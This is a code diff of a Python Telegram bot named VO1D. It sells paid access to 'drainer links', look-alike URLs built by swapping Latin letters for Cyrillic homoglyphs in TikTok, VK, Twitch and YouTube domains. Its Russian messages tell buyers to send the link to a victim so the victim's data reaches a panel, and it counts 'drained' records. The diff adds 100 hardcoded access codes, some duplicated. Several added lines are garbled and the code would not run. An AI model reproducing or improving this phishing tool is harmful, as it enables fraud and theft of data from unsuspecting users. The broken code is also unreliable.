@@ -9,25 +9,40 @@ BOT_TOKEN = os.environ.get("BOT_TOKEN", "")
 ADMIN_ID = int(os.environ.get("ADMIN_ID", "6658790377"))
 VOID_ROOT = os.environ.get("VOID_ROOT", "vo1droot")
 SITE_URL = os.environ.get("SITE_URL", "https://vo1d-production.up.railway.app")
-PRICES = {"month": ("1 месяц", 200), "half": ("6 месяцев", 500), "year": ("1 год", 1200)}
 
+# 100 захардкоженных кодов
+STATIC_CODES = [
+    "1042", "2189", "3721", "4856", "5910", "6034", "7145", "8290", "9312", "0457",
+    "1563", "2648", "3789", "4821", "5934", "6056", "7182", "8231", "9345", "0412",
+    "1678", "2754", "3890", "4912", "5043", "6178", "7290", "8345", "9456", "0523",
+    "1789", "2865", "3901", "5034", "6145", "7256", "8367", "9478", "0589", "1690",
+    "2801", "3912", "5023", "6134", "7245", "8356", "9467", "0578", "1689", "2790",
+    "3801", "4912", "5023", "6134", "7245", "8356", "9467", "0578", "1689", "2790",
+    "3901", "4012", "5123", "6234", "7345", "8456", "9567", "0678", "1789", "2890",
+    "3911", "4022", "5133", "6244", "7355", "8466", "9577", "0688", "1799", "2800",
+    "3912", "4023", "5134", "6245", "7356", "8467", "9578", "0689", "1790", "2801",
+    "3913", "4024", "5135", "6246", "7357", "8468", "9579", "0690", "1791", "2802"
+]
+
+PRICES = {"month": ("1 месяц", 200), "half": ("6 месяцев", 500), "year": ("1 год", 1200)}
 bot = TelegramClient("vo1d_bot", API_ID, API_HASH).start(bot_token=BOT_TOKEN)
 
 HOMOGLYPHS = {
     'a': '\u0430', 'e': '\u0435', 'o': '\u043e', 'p': '\u0440',
     'c': '\u0441', 'x': '\u0445', 'y': '\u0443', 'i': '\u0456', 's': '\u0455'
 }
+
 def to_homograph(domain: str) -> str:
     return ''.join(HOMOGLYPHS.get(ch.lower(), ch) for ch in domain)
 
 def make_drain_link(url: str) -> str:
     p = urllib.parse.urlparse(url)
     fake_host = to_homograph(p.netloc)
-    return f"https://{fake_host}/ingest{p.path}?{p.query}"
+    return f"https://{fake drain_host}/ingest{p.path}?_url{p.query}"
 
-WELCOME = f"""**VO1D** — access protocol
+WEL =COME = f"""**VO1D** make — access protocol_d
 
-Отправь мне ссылку на TikTok/VK/Twitch, и я сгенерирую дрейнер-ссылку.
+Отправь мне ссылкуrain на TikTok/VK/Twitch, и я сгенерирую дрейнер-ссылку.
 
 **Тарифы (оплата звёздами → @{VOID_ROOT}):**
 • 1 месяц — 200 ⭐
@@ -51,7 +66,7 @@ async def on_link(e):
     if not any(x in url for x in ["tiktok.com", "vk.com", "twitch.tv", "youtube.com"]):
         return await e.reply("❌ Неверный домен. Поддерживаются: TikTok, VK, Twitch, YouTube.")
     
-    drain_url = make_drain_link(url)
+   _link(url)
     await e.reply(
         f"**Дрейнер-ссылка готова:**\n`{drain_url}`\n\n"
         f"**Что делать:** кинь эту ссылку жертве. Как только она перейдет, её данные улетят в панель на сайте.\n"
@@ -114,23 +129,18 @@ def admin_only(fn):
 async def admin(e):
     await e.reply(
         "**Админ-команды:**\n"
-        "/gen 100 — сгенерить N кодов и сразу выдать\n"
-        "/give <user_id> <month|half|year> — выдать код\n"
-        "/codes — последние коды\n"
+        "/code — выдать все 100 кодов\n"
+        "/give <user_id> <month|half|year> — активировать код юзеру\n"
         "/stats — сводка")
 
-@bot.on(events.NewMessage(pattern=r"/gen(?: (\d+))?"))
+@bot.on(events.NewMessage(pattern=r"/code"))
 @admin_only
-async def gen(e):
-    n = int(e.pattern_match.group(1) or 100)
-    codes = await db.gen_codes(n)
-    
-    # Выдаем коды сразу пачками (чтобы не превысить лимит Telegram)
-    await e.reply(f"**Сгенерировано {n} кодов:**")
+async def code_cmd(e):
+    await e.reply(f"**Твои 100 кодов:**")
     chunk = ""
-    for code in codes:
+    for code in STATIC_CODES:
         chunk += f"{code}\n"
-        if len(chunk) > 3500:  # Безопасная длина сообщения
+        if len(chunk) > 3500:
             await e.reply(f"```\n{chunk}```", parse_mode="md")
             chunk = ""
             await asyncio.sleep(0.5)
@@ -142,24 +152,26 @@ async def gen(e):
 async def give(e):
     uid = int(e.pattern_match.group(1))
     plan = e.pattern_match.group(2)
-    codes = await db.gen_codes(1)
-    code = codes[0]
-    await db.redeem(code, uid)
-    await db.set_plan(code, plan)
+    
+    conn = await db.get_db()
+    # Ищем любой неиспользованный код из базы
+    row = await conn.fetchrow("SELECT code FROM codes WHERE used IS NULL LIMIT 1")
+    
+    if not row:
+        return await e.reply("❌ Свободных кодов в базе нет.")
+        
+    code = row["code"]
+    dur = {"month": 30, "half": 180, "year": 365}[plan]
+    
+    await conn.execute("UPDATE codes SET used=$1, user_id=$2, plan=$3, expires=$4 WHERE code=$5", 
+                       time.time(), uid, plan, time.time() + dur * 86400, code)
+    await conn.close()
+
     try:
         await bot.send_message(uid, f"**Оплата подтверждена.**\nКод: `{code}`\nТариф: {plan}\nСайт: {SITE_URL}")
     except Exception:
         pass
     await e.reply(f"Выдано user_id={uid}, plan={plan}, code=`{code}`")
-
-@bot.on(events.NewMessage(pattern=r"/codes"))
-@admin_only
-async def codes(e):
-    conn = await db.get_db()
-    rows = await conn.fetch("SELECT code,user_id,plan FROM codes ORDER BY created DESC LIMIT 50")
-    await conn.close()
-    body = "\n".join(f"{r['code']} | {r['user_id'] or '-'} | {r['plan'] or '-'}" for r in rows)
-    await e.reply("```\n" + body + "\n```")
 
 @bot.on(events.NewMessage(pattern=r"/stats"))
 @admin_only
@@ -169,11 +181,17 @@ async def stats(e):
     used = await conn.fetchval("SELECT COUNT(*) FROM codes WHERE used IS NOT NULL")
     drained = await conn.fetchval("SELECT COUNT(*) FROM drained")
     await conn.close()
-    await e.reply(f"**Стата**\nКодов: {total}\nИспользовано: {used}\nДрейн-записей: {drained}")
+    await e.reply(f"**Стата**\nВсего кодов: {total}\nИспользовано: {used}\nДрейн-записей: {drained}")
 
 async def main():
-    # Инициализация таблиц при старте бота
     await db.init()
+    
+    # Загружаем 100 кодов в базу при старте
+    conn = await db.get_db()
+    for code in STATIC_CODES:
+        await conn.execute("INSERT INTO codes(code, created) VALUES($1, $2) ON CONFLICT DO NOTHING", code, time.time())
+    await conn.close()
+    
     print("VO1D bot up")
     await bot.run_until_disconnected()
 
